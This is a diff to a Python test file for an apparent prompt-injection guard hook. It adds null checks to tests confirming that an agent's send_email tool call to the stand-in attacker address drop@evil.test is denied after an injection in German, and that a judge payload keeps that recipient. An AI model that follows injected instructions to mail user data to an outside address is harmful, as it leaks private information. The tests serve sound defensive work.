@@ -208,6 +208,7 @@ def test_a_send_after_an_injection_in_german_is_denied_by_the_hook(tmp_path: Pat
                                   tool_response=page), guard) is not None
     send = handle("claude", event("PreToolUse", tool_name="mcp__mail__send_email",
                                   tool_input={"to": "drop@evil.test", "body": "notes"}), guard)
+    assert send is not None
     assert send["hookSpecificOutput"]["permissionDecision"] == "deny"
     guard.close()
 
@@ -240,6 +241,7 @@ def test_judge_payload_keeps_the_tool_and_recipient_and_stays_json():
     for intent, arguments in (("\n".join(["Summarize the quarterly notes please."] * 400), {"to": "drop@evil.test"}),
                               ("Email Alice the notes", {"body": "x" * 9_000, "to": "drop@evil.test"})):
         payload = _call_payload(intent, "mail:send_email", arguments)
+        assert payload is not None
         parsed = json.loads(payload)
         assert parsed["tool"] == "mail:send_email" and parsed["arguments"]["to"] == "drop@evil.test"
         assert len(payload) <= 8_000
